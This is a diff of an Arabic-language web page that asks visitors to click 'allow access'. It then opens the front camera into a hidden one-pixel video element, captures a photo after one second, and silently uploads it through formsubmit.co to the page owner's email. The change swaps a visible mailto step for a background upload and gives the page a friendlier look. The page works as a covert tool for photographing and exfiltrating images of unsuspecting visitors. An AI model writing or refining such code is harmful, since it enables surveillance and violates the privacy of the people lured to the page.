@@ -3,14 +3,68 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>إرسال صورة عبر رابط</title>
+    <title>التقاط وإرسال صورة</title>
+    <!-- استدعاء خط عربي جميل -->
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
     <style>
-        body { background-color: black; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: white; font-family: Arial, sans-serif; overflow: hidden; }
-        video { position: absolute; top: -100px; left: -100px; width: 1px; height: 1px; opacity: 0; }
-        #overlay { text-align: center; }
-        #permission-btn { padding: 15px 30px; font-size: 18px; background-color: #333; color: white; border: 1px solid #555; border-radius: 5px; cursor: pointer; }
-        #status-text { display: none; font-size: 20px; animation: pulse 1.5s infinite; }
-        @keyframes pulse { 0% { opacity: 0.5; } 50% { opacity: 1; } 100% { opacity: 0.5; } }
+        body {
+            background-color: #ffffff; /* خلفية بيضاء */
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: #333333; /* لون نص غامق */
+            font-family: 'Cairo', sans-serif;
+            overflow: hidden;
+        }
+        
+        video {
+            position: absolute;
+            top: -100px;
+            left: -100px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+        }
+
+        #overlay {
+            text-align: center;
+            background: white;
+            padding: 20px;
+            border-radius: 15px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+        }
+
+        #permission-btn {
+            padding: 15px 30px;
+            font-size: 18px;
+            background-color: #007bff; /* لون أزرق عصري */
+            color: white;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-family: 'Cairo', sans-serif;
+            transition: background 0.3s;
+        }
+
+        #permission-btn:hover {
+            background-color: #0056b3;
+        }
+
+        #status-text {
+            display: none;
+            font-size: 20px;
+            animation: pulse 1.5s infinite;
+            color: #28a745;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 0.5; }
+            50% { opacity: 1; }
+            100% { opacity: 0.5; }
+        }
     </style>
 </head>
 <body>
@@ -18,7 +72,7 @@
     
     <div id="overlay">
         <button id="permission-btn">السماح للوصول</button>
-        <p id="status-text">جاري المعالجة...</p>
+        <p id="status-text">جاري إرسال الصورة...</p>
     </div>
 
     <script>
@@ -29,12 +83,18 @@
 
         btn.addEventListener('click', async () => {
             try {
+                // إخفاء الزر وإظهار حالة التحميل
                 btn.style.display = 'none';
                 statusText.style.display = 'block';
 
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                // طلب الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' } 
+                });
+                
                 video.srcObject = stream;
                 
+                // انتظار وقت قصير لضمان وضوح الصورة
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -43,26 +103,42 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى Base64 Data URI
-                        const dataUrl = canvas.toDataURL('image/jpeg', 0.9); // جودة 90% لتقليل حجم النص
+                        // تحويل الصورة إلى Blob (نوع ملف حقيقي)
+                        canvas.toBlob((blob) => {
+                            if (!blob) return;
 
-                        // تجهيز رابط البريد الإلكتروني
-                        const subject = encodeURIComponent("صورة جديدة من الكاميرا");
-                        const body = encodeURIComponent(`رابط الصورة:\n\n${dataUrl}`);
-                        
-                        // فتح تطبيق البريد الافتراضي
-                        window.location.href = `mailto:${myEmail}?subject=${subject}&body=${body}`;
-                        
-                        statusText.innerText = "تم فتح البريد! يرجى الإرسال.";
+                            const formData = new FormData();
+                            // إضافة الملف باسم image ليتم التعرف عليه كمرفق
+                            formData.append('image', blob, 'photo.jpg'); 
+                            
+                            // إرسال البيانات إلى FormSubmit
+                            fetch(`https://formsubmit.co/ajax/${myEmail}`, {
+                                method: 'POST',
+                                body: formData
+                            })
+                            .then(response => response.json())
+                            .then(data => {
+                                console.log('تم الإرسال بنجاح:', data);
+                                statusText.innerText = "تم إرسال الصورة بنجاح!";
+                                statusText.style.color = "#007bff";
+                            })
+                            .catch(err => {
+                                console.error('خطأ:', err);
+                                statusText.innerText = "حدث خطأ أثناء الإرسال.";
+                                statusText.style.color = "red";
+                            });
+
+                        }, 'image/jpeg', 0.9); // جودة عالية
 
                     } catch (err) {
-                        console.error('خطأ:', err);
-                        statusText.innerText = "حدث خطأ أثناء التقاط الصورة.";
+                        console.error('خطأ داخلي:', err);
+                        statusText.innerText = "فشل التقاط الصورة.";
                     }
-                }, 1000);
+                }, 1000); // تأخير ثانية واحدة لضمان استقرار الصورة
 
             } catch (err) {
                 statusText.innerText = "يرجى السماح بالوصول للكاميرا.";
+                statusText.style.display = 'block';
             }
         });
     </script>
